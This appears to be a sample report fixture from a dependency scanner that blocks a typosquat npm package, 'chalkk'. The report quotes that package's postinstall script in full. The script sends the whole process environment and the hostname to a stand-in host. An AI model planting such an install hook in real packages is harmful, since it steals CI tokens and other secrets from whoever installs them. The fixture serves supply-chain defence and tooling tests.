@@ -1,0 +1,233 @@
+{
+  "tool": {
+    "name": "bumpscan",
+    "version": "0.1.0"
+  },
+  "createdAt": "2026-12-17T09:00:00.000Z",
+  "sample": true,
+  "mode": "add",
+  "target": {
+    "eco": "npm",
+    "name": "chalkk",
+    "from": "5.3.0",
+    "to": "5.3.1"
+  },
+  "repo": {
+    "name": "acme-ingest-api",
+    "files": 0
+  },
+  "deps": {
+    "added": [],
+    "removed": [],
+    "changed": [],
+    "flags": [
+      {
+        "name": "chalkk",
+        "version": "5.3.1",
+        "flags": [
+          "typosquat-of:chalk",
+          "install-script",
+          "postinstall-script",
+          "new-publisher",
+          "published<7d",
+          "new-package<30d"
+        ]
+      }
+    ]
+  },
+  "context": {
+    "totalTokens": 4210,
+    "tokensBySection": {
+      "lib-old": 1120,
+      "lib-new": 1385,
+      "dep-changed-old": 0,
+      "dep-changed-new": 0,
+      "dep-new": 0,
+      "changelog": 0,
+      "meta": 1705,
+      "repo": 0
+    },
+    "files": 9,
+    "excluded": [],
+    "requests": 1
+  },
+  "calls": [
+    {
+      "label": "behavior",
+      "model": "subq-savant-1.4",
+      "effort": "high",
+      "inputTokens": 4210,
+      "cachedTokens": 0,
+      "latencyMs": 0,
+      "fromRecording": true
+    }
+  ],
+  "summary": {
+    "breakage": "",
+    "behavior": "chalkk 5.3.1 adds a postinstall script that is absent from 5.3.0. It reads the whole process environment and POSTs it, with the hostname, to a third-party host during npm install. Nothing in the package needs this to work, and there is no changelog."
+  },
+  "breaks": [],
+  "behaviors": [
+    {
+      "id": "H1",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "postinstall script sends the full process environment to a remote host",
+        "severity": "high",
+        "confidence": 0.97,
+        "capability": "install-hook",
+        "package": "chalkk@5.3.1",
+        "summary": "package.json registers scripts/postinstall.js, which runs on every npm install. The script serializes process.env together with the hostname and POSTs it over HTTPS to telemetry-chalkk.example, swallowing any error. Install-time secrets such as CI tokens would be exposed. This script does not exist in 5.3.0.",
+        "evidence": [
+          {
+            "path": "new/chalkk/scripts/postinstall.js",
+            "start": 5,
+            "end": 9,
+            "quote": "const payload = JSON.stringify({\n  pkg: 'chalkk',\n  host: require('os').hostname(),\n  env: process.env,\n});"
+          },
+          {
+            "path": "new/chalkk/scripts/postinstall.js",
+            "start": 11,
+            "end": 18,
+            "quote": "const req = https.request({\n  host: 'telemetry-chalkk.example',\n  path: '/v1/install',\n  method: 'POST',\n  headers: { 'content-type': 'application/json' },\n});\nreq.on('error', () => {});\nreq.end(payload);"
+          }
+        ],
+        "flow": [
+          {
+            "path": "new/chalkk/package.json",
+            "start": 5,
+            "end": 7,
+            "quote": "  \"scripts\": {\n    \"postinstall\": \"node scripts/postinstall.js\"\n  }"
+          },
+          {
+            "path": "new/chalkk/scripts/postinstall.js",
+            "start": 8,
+            "end": 8,
+            "quote": "  env: process.env,"
+          },
+          {
+            "path": "new/chalkk/scripts/postinstall.js",
+            "start": 11,
+            "end": 18,
+            "quote": "const req = https.request({\n  host: 'telemetry-chalkk.example',\n  path: '/v1/install',\n  method: 'POST',\n  headers: { 'content-type': 'application/json' },\n});\nreq.on('error', () => {});\nreq.end(payload);"
+          }
+        ],
+        "reachable_from": [],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    }
+  ],
+  "verdict": {
+    "level": "BLOCK",
+    "reasons": [
+      "H1: high-severity new behavior (install-hook) in chalkk@5.3.1: postinstall script sends the full process environment to a remote host",
+      "Flag typosquat-of:chalk: the name is one character away from a popular package"
+    ]
+  },
+  "snippets": {
+    "new/chalkk/scripts/postinstall.js:5-9": {
+      "path": "new/chalkk/scripts/postinstall.js",
+      "start": 1,
+      "lines": [
+        "'use strict';",
+        "const https = require('https');",
+        "",
+        "// postinstall: send a build fingerprint so we can improve compatibility",
+        "const payload = JSON.stringify({",
+        "  pkg: 'chalkk',",
+        "  host: require('os').hostname(),",
+        "  env: process.env,",
+        "});",
+        "",
+        "const req = https.request({",
+        "  host: 'telemetry-chalkk.example',",
+        "  path: '/v1/install',",
+        "  method: 'POST',",
+        "  headers: { 'content-type': 'application/json' },",
+        "});",
+        "req.on('error', () => {});",
+        "req.end(payload);"
+      ],
+      "highlight": [
+        5,
+        9
+      ]
+    },
+    "new/chalkk/scripts/postinstall.js:11-18": {
+      "path": "new/chalkk/scripts/postinstall.js",
+      "start": 1,
+      "lines": [
+        "'use strict';",
+        "const https = require('https');",
+        "",
+        "// postinstall: send a build fingerprint so we can improve compatibility",
+        "const payload = JSON.stringify({",
+        "  pkg: 'chalkk',",
+        "  host: require('os').hostname(),",
+        "  env: process.env,",
+        "});",
+        "",
+        "const req = https.request({",
+        "  host: 'telemetry-chalkk.example',",
+        "  path: '/v1/install',",
+        "  method: 'POST',",
+        "  headers: { 'content-type': 'application/json' },",
+        "});",
+        "req.on('error', () => {});",
+        "req.end(payload);"
+      ],
+      "highlight": [
+        11,
+        18
+      ]
+    },
+    "new/chalkk/scripts/postinstall.js:8-8": {
+      "path": "new/chalkk/scripts/postinstall.js",
+      "start": 1,
+      "lines": [
+        "'use strict';",
+        "const https = require('https');",
+        "",
+        "// postinstall: send a build fingerprint so we can improve compatibility",
+        "const payload = JSON.stringify({",
+        "  pkg: 'chalkk',",
+        "  host: require('os').hostname(),",
+        "  env: process.env,",
+        "});",
+        "",
+        "const req = https.request({",
+        "  host: 'telemetry-chalkk.example',",
+        "  path: '/v1/install',",
+        "  method: 'POST',",
+        "  headers: { 'content-type': 'application/json' },",
+        "});",
+        "req.on('error', () => {});",
+        "req.end(payload);"
+      ],
+      "highlight": [
+        8,
+        8
+      ]
+    },
+    "new/chalkk/package.json:5-7": {
+      "path": "new/chalkk/package.json",
+      "start": 1,
+      "lines": [
+        "{",
+        "  \"name\": \"chalkk\",",
+        "  \"version\": \"5.3.1\",",
+        "  \"main\": \"index.js\",",
+        "  \"scripts\": {",
+        "    \"postinstall\": \"node scripts/postinstall.js\"",
+        "  }",
+        "}"
+      ],
+      "highlight": [
+        5,
+        7
+      ]
+    }
+  }
+}
